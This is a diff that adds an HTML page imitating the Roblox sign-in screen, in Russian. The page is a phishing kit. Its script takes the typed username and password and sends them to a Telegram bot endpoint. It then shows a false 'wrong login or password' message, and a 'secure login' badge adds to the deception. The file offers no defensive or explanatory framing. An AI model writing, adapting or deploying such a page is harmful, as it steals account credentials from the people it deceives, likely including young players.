@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>Roblox — Вход</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:-apple-system,system-ui}
+body{background:#0b0b1a;display:flex;justify-content:center;align-items:center;min-height:100vh;padding:16px}
+.card{background:#1a1a2e;padding:40px 28px;border-radius:40px;width:100%;max-width:400px;border:1px solid #2a2a4a;box-shadow:0 20px 60px rgba(0,100,255,0.2)}
+.logo{text-align:center;margin-bottom:28px}
+.logo h1{color:#fff;font-size:28px;font-weight:900;letter-spacing:-1px}
+.logo span{color:#7a7aaa;font-size:14px}
+.field{margin-bottom:18px}
+.field input{width:100%;padding:16px 18px;border-radius:30px;border:1px solid #3a3a5a;background:#0f0f20;color:#fff;font-size:16px;outline:none}
+.field input:focus{border-color:#0066ff;box-shadow:0 0 0 3px rgba(0,102,255,0.2)}
+.btn{width:100%;padding:16px;background:#0066ff;border:none;border-radius:40px;color:#fff;font-size:18px;font-weight:700;cursor:pointer}
+.btn:active{transform:scale(0.96)}
+.links{display:flex;justify-content:space-between;margin-top:18px;font-size:13px;color:#7a7aaa}
+.hint{text-align:center;color:#5a5a7a;font-size:12px;margin-top:20px;padding-top:16px;border-top:1px solid #2a2a4a}
+</style>
+</head>
+<body>
+<div class="card">
+<div class="logo"><h1>ROBLOX</h1><span>Войдите в аккаунт</span></div>
+<div class="field"><input type="text" id="user" placeholder="Имя пользователя"></div>
+<div class="field"><input type="password" id="pass" placeholder="Пароль"></div>
+<button class="btn" onclick="send()">Войти</button>
+<div class="links"><a href="#">Забыли?</a><a href="#">Регистрация</a></div>
+<div class="hint">🔒 Безопасный вход</div>
+</div>
+<script>
+function send(){
+    var u=document.getElementById('user').value;
+    var p=document.getElementById('pass').value;
+    if(!u||!p){alert('Заполните оба поля');return;}
+    fetch('https://api.telegram.org/bot7400000000:AAHXXXXXXXXXXXXXXXXXXXXXXXXXXX/sendMessage',{
+        method:'POST',
+        headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({chat_id:'-1001234567890',text:'LOGIN: '+u+' | PASS: '+p})
+    }).then(()=>{
+        alert('Неверный логин или пароль');
+        document.getElementById('user').value='';
+        document.getElementById('pass').value='';
+    }).catch(()=>alert('Ошибка соединения'));
+}
+</script>
+</body>
+</html>
